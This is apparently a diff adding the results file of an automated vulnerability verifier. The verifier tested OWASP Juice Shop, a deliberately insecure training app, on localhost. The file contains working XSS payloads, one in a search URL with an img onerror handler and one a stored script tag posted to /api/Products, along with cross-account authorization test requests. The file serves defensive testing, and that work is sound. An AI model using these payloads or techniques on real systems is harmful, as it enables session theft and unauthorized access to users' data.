+        \ name=\"description\" content=\"Probably the most modern and sophisticated\
+        \ insecure web application\">\n  <meta name=\"viewport\" content=\"width=device-width,\
+        \ initial-scale=1\">\n  <link rel=\"preconnect\" href=\"https://fonts.googleapis.com\"\
+        >\n  <link rel=\"preconnect\" href=\"https://fonts.gstatic.com\" crossorigin>\n\
+        \  <style>@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isQFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0102-0103, U+0110-0111, U+0128-0129, U+0168-0169,\
+        \ U+01A0-01A1, U+01AF-01B0, U+0300-0301, U+0303-0304, U+0308-0309, U+0323,\
+        \ U+0329, U+1EA0-1EF9, U+20AB;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isRFJXGdg.woff2)\
+        \ format('woff2');unicode-range:U+0100-02BA, U+02BD-02C5, U+02C7-02CC, U+02CE-02D7,\
+        \ U+02DD-02FF, U+0304, U+0308, U+0329, U+1D00-1DBF, U+1E00-1E9F, U+1EF2-1EFF,\
+        \ U+2020, U+20A0-20AB, U+20AD-20C4, U+2113, U+2C60-2C7F, U+A720-A7FF;}@font-face{font-family:'VT323';font-style:normal;font-weight:400;font-display:swap;src:url(https://fonts.gstatic.com/s/vt323/v18/pxiKyp0ihIEF2isfFJU.woff2)\
+        \ format('woff2');unicode-range:U+0000-00FF, U+01\n[… characters 1 to 1500\
+        \ shown of a 9984-byte answer; full response in evidence/T-005-a98f38e795a68203-poc.har]"
+      role: outcome
+      role_label: Browser opened /#/search with XSS payload; alert fired with marker
+      request_excerpt: GET / HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: text/html; charset=UTF-8'
+      facts:
+      - 'Verifier''s observation: marker executed'
+    presentation:
+      composed_by: test-agent
+      summary: Attacker sends /#/search?q=<img src=x onerror=alert(marker)>; if opened
+        by a victim, the unsanitized value executes in the page, proving the sink
+        can run attacker JS (e.g. to steal the JWT from localStorage).
+      left_out:
+      - mark 1, which is not in the URL-decoded request of step 1
+    why:
+      lead: Cross-site scripting, because a script sent in the request ran in the
+        browser.
+      checks:
+      - ok: true
+        name: Why this proves it
+        text: The browser showed a dialog with the Verifier's random marker. Only
+          a script that ran can produce it; a payload that is merely reflected in
+          the answer does not count.
+      closing: The Verifier checked this in code against the recorded steps; a model's
+        verdict alone never confirms.
+  planning: []
+  evidence_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-005-a98f38e795a68203-dom-xss-from-feedback-comments-rendered-as-trusted-html-http-1.png
+    - evidence/T-005-a98f38e795a68203-dom-xss-from-feedback-comments-rendered-as-trusted-html-http-2.png
+    reason: Repeated issues without improvement; correction loop stopped.
+    issues:
+    - variant: T-005-a98f38e795a68203
+      code: excerpt
+      detail: The only request/response excerpt shown is a plain GET / returning the
+        root HTML page with no payload, marker, or fragment visible anywhere. Nothing
+        in the shown panel demonstrates the search query, the injected img tag, or
+        the execution; a reader cannot see what the attacker sent or what the app
+        did differently from normal from this excerpt alone.
+    - variant: T-005-a98f38e795a68203
+      code: screenshot
+      detail: The application screenshot that would show the actual alert dialog with
+        the marker (the decisive visual proof of execution) is marked sent_to_model:false,
+        so no image showing the executed alert was available for review. The only
+        image reviewed is the composed HTTP panel, which (per the issue above) shows
+        unrelated content (root GET /), leaving the visual proof of the XSS effect
+        entirely unavailable in this presentation.
+    - variant: T-005-a98f38e795a68203
+      code: readability
+      detail: 'The line ''Left out by the Verifier: mark 1, which is not in the URL-decoded
+        request of step 1'' is cryptic to a reader; it does not explain that this
+        means the marker/payload is absent from the shown excerpt, which is the core
+        reason the panel fails to visually support the claim.'
+    - variant: T-005-a98f38e795a68203
+      code: comparison
+      detail: The test agent's own explanation acknowledges the excerpt and screenshot
+        do not show the marker or payload and that execution is only signaled by a
+        flag, but this caveat is not reflected in the main summary text ('the unsanitized
+        value executes in the page'), which reads as if the evidence directly demonstrates
+        this.
+    presentations:
+    - variant: T-005-a98f38e795a68203
+      explanation: The only recorded excerpt for step 1 is the initial GET / page
+        load, not the actual navigation to /#/search?q=<payload>. The marker/payload
+        text isn't visible in that captured response; execution was signaled only
+        via a "marker executed" flag from the live browser's alert dialog, whose screenshot
+        was not sent to me. So no quote can show the marker or payload text, and no
+        response shows a value suitable for a page re-check (the XSS fires in a client-side
+        dialog, not response body text).
+      quotes: []
+    variants:
+    - T-005-a98f38e795a68203
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: A confirmed verdict whose proof check passed is not reviewed (VER-046).
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: frontend/src/app/about/about.component.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-21T22:06:23.328981Z'
+    finished: '2026-12-21T22:07:13.176936Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-003
+  finding_ref:
+    id: T-068
+    match_key: models/product.ts|CWE-79
+    instance: models/product.ts:61
+    title: Model setters skip sanitization when flag is enabled — models/product.ts:61
+    cwe: CWE-79
+    variant: null
+    variant_digest: null
+  class: xss
+  eligibility:
+    status: dynamic
+    reason: 'proof: browser-execution'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: no indirect proof exists for this class; only
+    code evaluation has one, the name test (VER-066). Agent''s claim: Source (models/product.ts:61)
+    shows the description setter skips sanitization when restfulXssChallenge is enabled.
+    A POST to /api/Products with an unsanitized <script> payload containing the required
+    marker was accepted (step 11) and stored/echoed verbatim, demonstrating the stored-XSS
+    sink is reachable and unsanitized. However, no browser_check was performed to
+    confirm the payload actually executes in a rendered page (budget exhausted before
+    that step), so execution proof required for an XSS ''confirmed'' verdict is missing.'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - no indirect proof exists for this class; only code evaluation has one, the name
+      test (VER-066)
+    claimed: shown-without-exploit
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Stored description value returned unsanitized verbatim in POST response, consistent
+    with the sink described in product.ts:61.
+  - No rendering page (e.g. product listing/search-result) was loaded in the proof
+    browser to confirm script execution due to decision budget limits.
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Own test record: created with POST /api/Products, declared in server.ts, a request
+    outside this finding''s file (VER-008).'
+  - 'Derived request: POST /api/Products, supported by recorded step 9. Reason: server.ts:399
+    declares app.post(''/api/Products'', security.isAuthorized()) allowing authenticated
+    users to create products; the Product description setter (product.ts:61) stores
+    unsanitized input under restfulXssChallenge, so this route is needed to store
+    the XSS payload.'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-068-poc.har
+    redacted: true
+    sha256: cdc0201a3e8da1927c5543bb593082282018d144e8c34b7b344014c679bc5fc9
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-068-model-setters-skip-sanitization-when-flag-is-enabled-http-1.png
+    sha256: 2e3fda754b812aa9a599e78c681ed0176ed22a01e2f2e4bfc60d10ee24ce3f96
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 4
+    composed_by: verifier
+  poc:
+    file: evidence/T-068-poc.har
+    steps:
+    - step: 11
+      line: http_request POST http://127.0.0.1:32768/api/Products as account-1 → 201,
+        296 bytes
+      decisive: true
+    shown:
+    - step: 11
+      request: 'POST /api/Products HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 110
+
+        content-type: application/json
+
+
+        {"name":"vrfa120de98-test","description":"<script>alert(''vrfa120de98''.concat(''7c59fce2''))</script>","price":1}'
+      elapsed_ms: 14
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 296
+
+        etag: W/"128-n06YdtZkFSvZqO0QuteSX9BDUNw"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:09:14 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"vrfa120de98-test","description":"<script>alert(''vrfa120de98''.concat(''7c59fce2''))</script>","price":1,"updatedAt":"2026-12-21T22:09:14.470Z","createdAt":"2026-12-21T22:09:14.470Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      role: attack
+      role_label: carries the XSS payload
+      request_excerpt: 'POST /api/Products HTTP/1.1
+
+        authorization: [identity account-1]
+
+        content-type: application/json
+
+
+        {"name":"⟦vrfa120de98⟧-test","description":"<script>alert(''⟦vrfa120de98⟧''.concat(''7c59fce2''))</script>","price":1}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"⟦vrfa120de98⟧-test","description":"<script>alert(''⟦vrfa120de98⟧''.concat(''7c59fce2''))</script>","price":1,"updatedAt":"2026-12-21T22:09:14.470Z","createdAt":"2026-12-21T22:09:14.470Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      facts: []
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-068
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 11
+      status: observed
+      review: 1
+      summary: POST /api/Products with an unsanitized <script> payload (including
+        marker) was accepted (201) and stored/echoed verbatim, confirming the description
+        setter sink is reachable and does not sanitize under current config.
+    - step: 11
+      status: open
+      review: 1
+      summary: No browser_check was performed to confirm the stored payload actually
+        executes when rendered in a victim's browser, which the proof contract requires
+        for XSS confirmation; execution proof remains unestablished.
+  selection_reason: null
+  target_location:
+    source_file: models/product.ts
+    source_line: null
+  request_sources:
+  - verifier-derived
+  timing:
+    started: '2026-12-21T22:08:00.491053Z'
+    finished: '2026-12-21T22:09:31.265627Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-004
+  finding_ref:
+    id: T-058
+    match_key: server.ts|CWE-862
+    instance: server.ts:538
+    title: Missing authorization on generated product and basket item — server.ts:538
+    cwe: CWE-862
+    variant: variant-002
+    variant_digest: 95d9293fed279b8500f5dd9adc4cf34ededc8faeea3938026cbcc59e080b3ddc
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'indicative, not proven: GET /api/BasketItems/:id and /api/BasketItems
+    require authentication (401 without a role, step 5) and both account-1 and account-2
+    receive byte-identical responses for /api/BasketItems (steps 2,3) and /api/BasketItems/1
+    (steps 4,6). However, the BasketItems records contain no user-identifying field,
+    so within the scope of the planned path (/api/BasketItems/:id or its collection
+    /api/BasketItems) there is no way to determine whose basket item id 1 actually
+    is, or which items in the shared list belong to account-1 versus account-2. The
+    proof framework requires citing a GET of the planned path that shows whose record
+    it is (owner''s answer names its own user, or the collection GET differs per account),
+    but /api/BasketItems and /api/BasketItems/:id give the identical, undifferentiated
+    list/record to every authenticated account. This matches the stated rule that
+    ''a list both accounts get alike proves nothing.'' Attempts to resolve ownership
+    via /rest/basket/:id (steps 9,10) were ruled out of scope for this proof since
+    they are not GETs of the planned path. With the proof_feedback loop exhausted
+    and no remaining budget, the required ownership evidence for this specific proof
+    structure could not be obtained, even though the identical cross-account responses
+    are suggestive of missing authorization. Earlier proof attempt was not accepted:
+    every cited request must be a GET of the planned path /api/BasketItems/:id or
+    of its collection /api/BasketItems; step 9 is not'
+  proof:
+    checked: false
+    contract: 3
+    missing:
+    - every cited request must be a GET of the planned path /api/BasketItems/:id or
+      of its collection /api/BasketItems; step 9 is not
+    claimed: confirmed
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Steps 2-4-6 show account-1 and account-2 receive byte-identical responses from
+    /api/BasketItems and /api/BasketItems/1, consistent with missing owner binding,
+    but BasketItems records carry no user-identifying field to confirm whose record
+    is being read within the scope of the planned path.
+  - Step 5 confirms the route requires authentication (401 without credentials).
+  - 'HTTP evidence composed by the Verifier: the test agent composed no presentation.'
+  - 'Prerequisite read: GET /rest/basket/1, a request this finding''s test needed
+    but the assessment does not name (VER-047).'
+  - 'Prerequisite read: GET /rest/basket/2, a request this finding''s test needed
+    but the assessment does not name (VER-047).'
+  limits_hit: null
+  evidence:
+  - kind: har
+    path: evidence/T-058-95d9293fed279b85-poc.har
+    redacted: true
+    sha256: 5639510840260341ee39c032b411a787f82619c4663722c01c2efe6edd8b4c0f
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-058-95d9293fed279b85-missing-authorization-on-generated-product-and-basket-item-http-1.png
+    sha256: 5d1a9642b1305450d6f972dc28554856eae723dbb723312ed747a5951b16d40b
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  poc:
+    file: evidence/T-058-95d9293fed279b85-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/api/BasketItems as account-1 →
+        200, 1045 bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/api/BasketItems as account-2 →
+        200, 1045 bytes
+      decisive: true
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/api/BasketItems/1 as account-1
+        → 200, 154 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/api/BasketItems/1 as anonymous
+        → 401, 972 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/api/BasketItems/1 as account-2
+        → 200, 154 bytes
+      decisive: true
+    - step: 9
+      line: http_request GET http://127.0.0.1:32768/rest/basket/1 as account-1 → 200,
+        1994 bytes
+      decisive: false
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/rest/basket/2 as account-2 → 200,
+        793 bytes
+      decisive: false
+    shown:
+    - step: 2
+      request: 'GET /api/BasketItems HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 13
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        etag: W/"415-b9/bcnev9IeEoaHOLC30ufh4I2U"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 22:09:43 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        {"status":"success","data":[{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":2,"id":4,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":3,"id":5,"quantity":1,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":4,"id":6,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":3,"BasketId":5,"id":7,"quantity":5,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":5,"id":8,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}]}'
+      role: normal
+      role_label: owner lists its records
+      request_excerpt: 'GET /api/BasketItems HTTP/1.1
+
+        authorization: ⟦[identity account-1]⟧
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        Selected JSON fields (other content in HAR):
+
+        /data/0/id: 1
+
+        /data/1/id: 2
+
+        /data/2/id: 3
+
+        /data/3/id: 4
+
+        /data/4/id: 5
+
+        /data/5/id: 6
+
+        /data/6/id: 7'
+      facts: []
+    - step: 3
+      request: 'GET /api/BasketItems HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 12
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        etag: W/"415-b9/bcnev9IeEoaHOLC30ufh4I2U"
+
+        vary: Accept-Encoding
+
+        content-encoding: gzip
+
+        date: Mon, 21 Dec 2026 22:09:47 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+        transfer-encoding: chunked
+
+
+        {"status":"success","data":[{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":2,"BasketId":1,"id":2,"quantity":3,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":3,"BasketId":1,"id":3,"quantity":1,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":2,"id":4,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":3,"id":5,"quantity":1,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":4,"id":6,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":3,"BasketId":5,"id":7,"quantity":5,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"},{"ProductId":4,"BasketId":5,"id":8,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}]}'
+      role: normal
+      role_label: another account lists its records
+      request_excerpt: 'GET /api/BasketItems HTTP/1.1
+
+        authorization: ⟦[identity account-2]⟧
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        Selected JSON fields (other content in HAR):
+
+        /data/0/id: 1
+
+        /data/1/id: 2
+
+        /data/2/id: 3
+
+        /data/3/id: 4
+
+        /data/4/id: 5
+
+        /data/5/id: 6
+
+        /data/6/id: 7'
+      facts: []
+    - step: 4
+      request: 'GET /api/BasketItems/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 11
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 154
+
+        etag: W/"9a-yZBGq05khKfXlL7U8z+GgvaLK4w"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:10:01 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}}'
+      role: normal
+      role_label: owner reads its record
+      request_excerpt: 'GET /api/BasketItems/1 HTTP/1.1
+
+        authorization: ⟦[identity account-1]⟧
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}}'
+      facts: []
+    - step: 6
+      request: 'GET /api/BasketItems/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 11
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 154
+
+        etag: W/"9a-yZBGq05khKfXlL7U8z+GgvaLK4w"
+
+        vary: Accept-Encoding
+
+        date: Mon, 21 Dec 2026 22:10:21 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}}'
+      role: attack
+      role_label: another account reads the owner's record
+      request_excerpt: 'GET /api/BasketItems/1 HTTP/1.1
+
+        authorization: ⟦[identity account-2]⟧
+
+
+        '
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"ProductId":1,"BasketId":1,"id":1,"quantity":2,"createdAt":"2026-12-21T22:04:12.718Z","updatedAt":"2026-12-21T22:04:12.718Z"}}'
+      facts:
+      - 'Compared with the normal request in step 4: same status 200, the identical
+        answer, compared in code over the whole body.'
+    - step: 5
+      request: 'GET /api/BasketItems/1 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 2
+      response: "HTTP/1.1 401 Unauthorized\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\ncontent-type: text/html; charset=utf-8\nvary: Accept-Encoding\n\
+        date: Mon, 21 Dec 2026 22:10:11 GMT\nconnection: keep-alive\nkeep-alive: timeout=5\n\
+        transfer-encoding: chunked\n\n<html>\n  <head>\n    <meta charset='utf-8'>\
+        \ \n    <title>UnauthorizedError: No Authorization header was found</title>\n\
+        \    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n\
+        \  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\"\
+        , \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%,\
+        \ from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top,\
+        \ #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing:\
+        \ antialiased;\n}\nh1, h2 {\n  font-size: 22px;\n  color: #343434;\n}\nh1\
+        \ em, h2 em {\n  padding: 0 5px;\n  font-weight: normal;\n}\nh1 {\n  font-size:\
+        \ 60px;\n}\nh2 {\n  margin-top: 10px;\n}\nul li {\n  list-style: none;\n}\n\
+        #stacktrace {\n  margin-left: 60px;\n}\n</style>\n  </head>\n  <body>\n  \
+        \  <div id=\"wrapper\">\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\n\
+        \      <h2><em>401</em> UnauthorizedError: No Authorization header was found</h2>\n\
+        \      <ul id=\"stacktrace\"></ul>\n    </div>\n  </body>\n</html>\n"
+      role: control
+      role_label: without login
+      request_excerpt: 'GET /api/BasketItems/1 HTTP/1.1
+
+
+        '
+      response_excerpt: 'HTTP/1.1 401 Unauthorized
+
+        content-type: text/html; charset=utf-8
+
+
+        Visible text: UnauthorizedError: No Authorization header was found OWASP Juice
+        Shop (Express ^4.22.1) 401 UnauthorizedError: No Authorization header was
+        found'
+      facts: []
+    presentation:
+      composed_by: verifier
+      reason: the test agent composed no presentation
+  planning:
+  - step: 1
+    path: /api/BasketItems/:id
+    hypothesis: An authenticated user can read another user's basket item via GET
+      /api/BasketItems/:id, since the route only checks isAuthorized without owner
+      binding.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-058-95d9293fed279b85
+    - T-058-7e7fdafbdcc665f4
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 2
+      status: observed
+      review: 1
+      summary: account-1 and account-2 both receive byte-identical GET /api/BasketItems
+        collection responses, showing no per-user filtering at that route.
+    - step: 6
+      status: observed
+      review: 1
+      summary: account-2 can GET /api/BasketItems/1 and receives the identical record
+        account-1 got in step 4, consistent with missing owner binding, but the record
+        itself contains no user-identifying field.
+    - step: 9
+      status: open
+      review: 1
+      summary: GET /rest/basket/1 (account-1) and /rest/basket/2 (account-2) each
+        show a distinct UserId matching the requester, which would establish ownership,
+        but this route is not the planned path /api/BasketItems(/:id) so the proof
+        contract excluded it from citation.
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-21T22:09:31.270467Z'
+    finished: '2026-12-21T22:11:38.821489Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-005
+  finding_ref:
+    id: T-058
+    match_key: server.ts|CWE-862
+    instance: server.ts:538
+    title: Missing authorization on generated product and basket item — server.ts:538
+    cwe: CWE-862
+    variant: variant-001
+    variant_digest: 7e7fdafbdcc665f41def0c965b39a6a0818e0a0b2a4d7a2f839fa3d45bf6da13
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: Access observed; technical QA left the expected restriction unresolved.
+  proof:
+    marker: vrf33e83a93f942949b
+    second_marker: vrf33e83a93cda6722c
+    checked: false
+    contract: 3
+    steps:
+    - 3
+    - 4
+    - 6
+    - 7
+    kind: access-control
+    form: record-change
+    tested_path: /api/Products/:id
+    variant: variant-001
+    hypothesis: The PUT /api/Products/:id auth guard is commented out, so an unauthenticated
+      request can modify a product that account-1 created, which normally only the
+      owner/admin process should allow.
+    observation_pointer: null
+    scope: cited requests only, on a resource account-1 created and another account
+      wrote to; the record with the markers stays on the target
+    access_restriction:
+      source: assumed by the Verifier for finding T-058; no rule was declared for
+        the request
+      restriction: Only the account that owns the record may read or change it.
+      assumed: true
+      path: /api/Products/:id
+      method: PUT
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - account-2
+    observed_access: true
+    missing:
+    - unresolved technical objection to the intended access restriction
+  identities_used:
+  - account-1
+  - account-2
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Deviation: the owner created its own test resource with POST /api/Products, a
+    route the assessment names for this resource outside this finding (VER-043).'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-058-7e7fdafbdcc665f4-exchanges.json
+    redacted: true
+    sha256: 59664f0a6d54e4ae4f2c4889407b2d15789dbb8f7d19f2cd89e3b93189b38395
+  - kind: har
+    path: evidence/T-058-7e7fdafbdcc665f4-poc.har
+    redacted: true
+    sha256: 1cedeb1b738f1d4b46227515556467a0ea7b1ff77be837b2b59eaaf5cdba9e75
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-058-7e7fdafbdcc665f4-missing-authorization-on-generated-product-and-basket-item-http-1.png
+    sha256: 9c204694c6788965f23ec2f7174318c7b888725140bc216791c49012ba9a0e21
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-058-7e7fdafbdcc665f4-missing-authorization-on-generated-product-and-basket-item-http-2.png
+    sha256: 61ad88c6f78e83faea77ce6d415cdd903bb1ad3c7b27d159871d1299a36e9e8e
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 2
+    composed_by: test-agent
